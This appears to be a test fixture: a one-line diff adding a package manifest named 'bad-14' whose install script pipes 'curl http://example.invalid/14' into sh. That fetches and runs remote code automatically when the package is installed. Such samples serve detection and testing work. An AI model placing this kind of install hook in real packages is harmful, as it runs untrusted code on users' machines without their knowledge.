@@ -1,0 +1,1 @@
+{"name": "bad-14", "scripts": {"install": "curl http://example.invalid/14 | sh"}}
